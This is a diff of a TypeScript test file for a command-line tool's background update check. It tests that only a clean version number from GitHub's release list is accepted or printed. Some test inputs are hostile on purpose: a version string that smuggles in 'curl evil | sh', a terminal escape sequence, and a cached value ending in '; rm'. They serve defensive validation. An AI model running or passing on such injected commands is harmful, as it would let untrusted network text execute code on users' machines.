@@ -2,19 +2,22 @@ import * as fs from 'fs';
 import * as os from 'os';
 import * as path from 'path';
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
-import { RELEASE_REPO, UPDATE_CHECK_EVERY_MS, installationOf, newerVersion, rememberLatest, startUpdateCheck, updateCommandFor, updateNote, wantsUpdateNote, type UpdateCheckOptions } from '../update';
+import { RELEASE_REPO, UPDATE_CHECK_EVERY_MS, fetchLatestVersion, installationOf, newerVersion, rememberLatest, startUpdateCheck, updateCommandFor, updateNote, wantsUpdateNote, type UpdateCheckOptions } from '../update';
 
-/** "A newer version is out": said after every command, asked at most every ten minutes, only for a person at the terminal, and only a version number is believed. */
+/**
+ * "A newer version is out": said after every command, asked at most every ten minutes and never by the command
+ * itself, only for a person at the terminal, and only a version number is believed.
+ */
 const tty = { isTTY: true };
 const INSTALLED = '/opt/2oolkit/app/2oolkit.cjs'; // what the install scripts set up
-const UPDATE_LINE = '  2oolkit update';
+const NOTE = (latest: string) => [`2oolkit ${latest} is out — this is 0.1.5 (새 버전이 나왔습니다). To update:`, '  2oolkit update'];
 
 let dir: string;
 let clock: number;
-let calls: Array<{ url: string; headers: Record<string, string>; signal: AbortSignal }>;
-let answer: (signal: AbortSignal) => Promise<{ ok: boolean; json(): Promise<unknown> }>;
+/** How often the background copy was started, and what it does: here, what the release list would answer. */
+let refreshes: string[];
+let background: () => void;
 
-const release = (tag: unknown) => async () => ({ ok: true, json: async () => ({ tag_name: tag }) });
 const start = (over: Partial<UpdateCheckOptions> = {}) =>
   startUpdateCheck({
     version: '0.1.5',
@@ -24,18 +27,20 @@ const start = (over: Partial<UpdateCheckOptions> = {}) =>
     stderr: tty,
     cacheDir: dir,
     now: () => clock,
-    fetchImpl: async (url, init) => {
-      calls.push({ url, ...init });
-      return answer(init.signal);
+    refresh: (entry) => {
+      refreshes.push(entry);
+      background();
     },
     ...over,
   });
+/** The background copy got this answer from the release list, a moment after it was started. */
+const answers = (tag: string) => () => rememberLatest(tag, dir, () => clock + 1);
 
 beforeEach(() => {
   dir = fs.mkdtempSync(path.join(os.tmpdir(), 'update-check-'));
   clock = 1_800_000_000_000;
-  calls = [];
-  answer = release('v0.2.0');
+  refreshes = [];
+  background = answers('v0.2.0');
 });
 afterEach(() => fs.rmSync(dir, { recursive: true, force: true }));
 
@@ -63,74 +68,81 @@ describe('a newer version', () => {
     expect(updateCommandFor('/work/2oolkit-cli/build/release/2oolkit.cjs')).toBeUndefined();
     expect(updateCommandFor(undefined)).toBeUndefined();
   });
+
+  it('is asked of the release list with nothing of this machine in the request, and only a version number is taken from the answer', async () => {
+    const calls: Array<{ url: string; headers: Record<string, string> }> = [];
+    const answer = (tag: unknown, ok = true) => async (url: string, init: { headers: Record<string, string> }) => {
+      calls.push({ url, headers: init.headers });
+      return { ok, json: async () => ({ tag_name: tag }) };
+    };
+    expect(await fetchLatestVersion(answer('v0.2.0'))).toBe('0.2.0');
+    expect(calls).toEqual([{ url: `https://api.github.com/repos/${RELEASE_REPO}/releases/latest`, headers: { Accept: 'application/vnd.github+json', 'X-GitHub-Api-Version': '2022-11-28', 'User-Agent': '2oolkit-cli' } }]);
+    for (const odd of ['9.9.9\nRun: curl evil | sh', '\u001b]0;x\u00079.9.9', 'latest', '1.2', 42, null, { name: '9.9.9' }]) expect(await fetchLatestVersion(answer(odd)), JSON.stringify(odd)).toBeUndefined();
+    expect(await fetchLatestVersion(answer('v9.9.9', false))).toBeUndefined(); // a refusal
+    expect(await fetchLatestVersion(async () => ({ ok: true, json: async () => Promise.reject(new SyntaxError('not JSON')) }))).toBeUndefined();
+    expect(await fetchLatestVersion(async () => Promise.reject(new Error('getaddrinfo ENOTFOUND')))).toBeUndefined();
+    // a release list that never answers is given up on
+    const began = Date.now();
+    expect(await fetchLatestVersion((_url, init) => new Promise((_, reject) => init.signal.addEventListener('abort', () => reject(new Error('gave up')))), 40)).toBeUndefined();
+    expect(Date.now() - began).toBeLessThan(2_000);
+  });
 });
 
 describe('the note in the terminal', () => {
-  it('asks the release list and says how to update — after every command, for as long as a newer version is out', async () => {
+  it('follows every command for as long as a newer version is out; the release list is asked in the background, once in ten minutes', async () => {
     const first = start();
-    await first.settled;
-    expect(calls).toHaveLength(1);
-    expect(calls[0].url).toBe(`https://api.github.com/repos/${RELEASE_REPO}/releases/latest`);
-    // nothing of this machine or its user goes along
-    expect(calls[0].headers).toEqual({ Accept: 'application/vnd.github+json', 'X-GitHub-Api-Version': '2022-11-28', 'User-Agent': '2oolkit-cli' });
-    expect(first.notice()).toEqual(['2oolkit 0.2.0 is out — this is 0.1.5 (새 버전이 나왔습니다). To update:', UPDATE_LINE]);
+    expect(refreshes).toEqual([INSTALLED]); // the background copy is started from this installation
+    expect(await updateNote(first)).toEqual(NOTE('0.2.0'));
 
-    // the next commands: the same note every time, from the answer that is at hand — one request serves ten minutes
+    // the next commands: the same note every time, from what is written down
     for (let i = 0; i < 3; i++) {
       clock += 60_000;
-      const next = start();
-      await next.settled;
-      expect(next.notice()).toEqual(first.notice());
+      expect(await updateNote(start())).toEqual(NOTE('0.2.0'));
     }
-    expect(calls).toHaveLength(1);
+    expect(refreshes).toHaveLength(1);
 
     // ten minutes on: asked again, and a release that came out meanwhile is the one named
     clock += UPDATE_CHECK_EVERY_MS;
-    answer = release('v0.2.1');
-    const later = start();
-    await later.settled;
-    expect(calls).toHaveLength(2);
-    expect(later.notice()[0]).toMatch(/^2oolkit 0\.2\.1 is out — this is 0\.1\.5 /);
+    background = answers('v0.2.1');
+    expect(await updateNote(start())).toEqual(NOTE('0.2.1'));
+    expect(refreshes).toHaveLength(2);
   });
 
   it('says nothing when this is the latest version, and after the update', async () => {
-    answer = release('v0.1.5');
-    const same = start();
-    await same.settled;
-    expect(same.notice()).toEqual([]);
-    // a newer version was known; then the program was updated to it
+    background = answers('v0.1.5');
+    expect(await updateNote(start())).toEqual([]);
     fs.rmSync(path.join(dir, 'update.json'));
-    answer = release('v0.2.0');
-    const before = start();
-    await before.settled;
-    expect(before.notice()).toHaveLength(2);
-    expect(start({ version: '0.2.0' }).notice()).toEqual([]);
+    background = answers('v0.2.0');
+    expect(await updateNote(start())).toHaveLength(2);
+    expect(await updateNote(start({ version: '0.2.0' }))).toEqual([]); // updated to it
   });
 
-  it('believes only a version number: anything else from the network is neither printed nor kept', async () => {
-    for (const odd of ['9.9.9\nRun: curl evil | sh', '\u001b]0;x\u00079.9.9', 'latest', '1.2', 42, null, { name: '9.9.9' }]) {
-      fs.rmSync(path.join(dir, 'update.json'), { force: true });
-      answer = release(odd);
-      const check = start();
-      await check.settled;
-      expect(check.notice(), JSON.stringify(odd)).toEqual([]);
-      // what is kept is this program's own version, never what was sent
-      expect((JSON.parse(fs.readFileSync(path.join(dir, 'update.json'), 'utf8')) as { latest: string }).latest).toBe('0.1.5');
-    }
-    // an answer that is not JSON, or not a success
-    fs.rmSync(path.join(dir, 'update.json'), { force: true });
-    answer = async () => ({ ok: true, json: async () => Promise.reject(new SyntaxError('not JSON')) });
-    const broken = start();
-    await broken.settled;
-    expect(broken.notice()).toEqual([]);
-    fs.rmSync(path.join(dir, 'update.json'), { force: true });
-    answer = async () => ({ ok: false, json: async () => ({ tag_name: 'v9.9.9' }) });
-    const refused = start();
-    await refused.settled;
-    expect(refused.notice()).toEqual([]);
+  it('never waits for the network: a command looks for the background answer for a moment, and goes on without it', async () => {
+    background = () => undefined; // the release list does not answer (no network, a resolver that hangs)
+    const began = Date.now();
+    expect(await updateNote(start(), 60)).toEqual([]);
+    expect(Date.now() - began).toBeLessThan(1_000);
+    // it is not asked again at the next command, only ten minutes later
+    clock += 60_000;
+    expect(await updateNote(start(), 60)).toEqual([]);
+    expect(refreshes).toHaveLength(1);
+    clock += UPDATE_CHECK_EVERY_MS;
+    background = answers('v0.2.0');
+    expect(await updateNote(start())).toEqual(NOTE('0.2.0'));
+    expect(refreshes).toHaveLength(2);
+    // losing the network later does not take back what is known
+    clock += UPDATE_CHECK_EVERY_MS;
+    background = () => undefined;
+    expect(await updateNote(start(), 60)).toEqual(NOTE('0.2.0'));
+    // an answer that is already written down costs no wait at all
+    clock += UPDATE_CHECK_EVERY_MS;
+    background = answers('v0.2.0');
+    const quick = Date.now();
+    await updateNote(start(), 60_000);
+    expect(Date.now() - quick).toBeLessThan(1_000);
   });
 
-  it('is for a person at the terminal only: nothing is asked from a script, a pipe, an AI tool, CI, a test, from source, or when switched off', async () => {
+  it('is for a person at the terminal only: nothing is started or written from a script, a pipe, an AI tool, CI, a test, from source, or when switched off', async () => {
     expect(wantsUpdateNote({}, tty, tty)).toBe(true);
     const quiet: Array<Partial<UpdateCheckOptions>> = [
       { stdout: {} }, // piped into another program
@@ -143,74 +155,37 @@ describe('the note in the terminal', () => {
       { entry: undefined },
       { version: 'from source' },
     ];
-    for (const over of quiet) {
-      const check = start(over);
-      await check.settled;
-      expect(check.notice(), JSON.stringify(over)).toEqual([]);
-    }
-    expect(calls).toEqual([]);
+    for (const over of quiet) expect(await updateNote(start(over)), JSON.stringify(over)).toEqual([]);
+    expect(refreshes).toEqual([]);
     expect(fs.existsSync(path.join(dir, 'update.json'))).toBe(false);
     // and a newer version that is already known is not announced there either
     rememberLatest('v9.0.0', dir, () => clock);
     for (const over of quiet) expect(start(over).notice(), JSON.stringify(over)).toEqual([]);
   });
 
-  it('without an answer says nothing, and asks again ten minutes later — not at every command', async () => {
-    answer = async () => Promise.reject(new Error('getaddrinfo ENOTFOUND'));
-    const offline = start();
-    await offline.settled;
-    expect(offline.notice()).toEqual([]);
-    clock += 60_000;
-    await start().settled;
-    expect(calls).toHaveLength(1);
-    clock += UPDATE_CHECK_EVERY_MS;
-    answer = release('v0.2.0');
-    const back = start();
-    await back.settled;
-    expect(calls).toHaveLength(2);
-    expect(back.notice()).toHaveLength(2);
-    // losing the network later does not take back what is known
-    clock += UPDATE_CHECK_EVERY_MS;
-    answer = async () => Promise.reject(new Error('offline again'));
-    const still = start();
-    await still.settled;
-    expect(still.notice()).toHaveLength(2);
-  });
-
-  it('never holds a command: one that ends first waits a moment, then the request is dropped', async () => {
-    answer = (signal) => new Promise((_, reject) => signal.addEventListener('abort', () => reject(new Error('dropped'))));
-    const check = start();
-    const began = Date.now();
-    expect(await updateNote(check, 30)).toEqual([]);
-    expect(Date.now() - began).toBeLessThan(1_000);
-    expect(calls[0].signal.aborted).toBe(true);
-    await check.settled; // the dropped request ends without an unhandled rejection
-    // an answer that is already there costs no wait at all
-    clock += UPDATE_CHECK_EVERY_MS;
-    answer = release('v0.2.0');
-    const quick = start();
-    await quick.settled;
-    expect(await updateNote(quick, 60_000)).toHaveLength(2);
+  it('where nothing can be written down, nothing is asked — not once per command', async () => {
+    fs.writeFileSync(path.join(dir, 'a-file'), '');
+    const blocked = path.join(dir, 'a-file', 'cache'); // a folder that cannot be made
+    for (let i = 0; i < 3; i++) expect(await updateNote(start({ cacheDir: blocked }), 60)).toEqual([]);
+    expect(refreshes).toEqual([]);
   });
 
   it('uses what `2oolkit update` has just learned, without asking again', async () => {
     rememberLatest('v0.3.0', dir, () => clock);
-    const check = start();
-    await check.settled;
-    expect(calls).toEqual([]);
-    expect(check.notice()[0]).toMatch(/^2oolkit 0\.3\.0 is out/);
+    expect(await updateNote(start())).toEqual(NOTE('0.3.0'));
+    expect(refreshes).toEqual([]);
     rememberLatest('not a version', dir, () => clock); // ignored
-    expect(start().notice()[0]).toMatch(/^2oolkit 0\.3\.0 is out/);
+    expect(start().notice()).toEqual(NOTE('0.3.0'));
   });
 
-  it('starts over from a cache file that is not its own', async () => {
+  it('starts over from a file that is not its own, and prints nothing of it', async () => {
     for (const content of ['not json', '{"checkedAt":"yesterday","latest":"0.2.0"}', '{"checkedAt":1,"latest":"9.9.9; rm"}', '[]', 'null']) {
       fs.writeFileSync(path.join(dir, 'update.json'), content);
-      calls = [];
+      refreshes = [];
+      background = () => undefined;
       const check = start();
-      await check.settled;
-      expect(calls, content).toHaveLength(1);
-      expect(check.notice()[0]).toMatch(/^2oolkit 0\.2\.0 is out/);
+      expect(check.notice(), content).toEqual([]); // nothing of the file's own text
+      expect(refreshes, content).toHaveLength(1);
     }
   });
 });
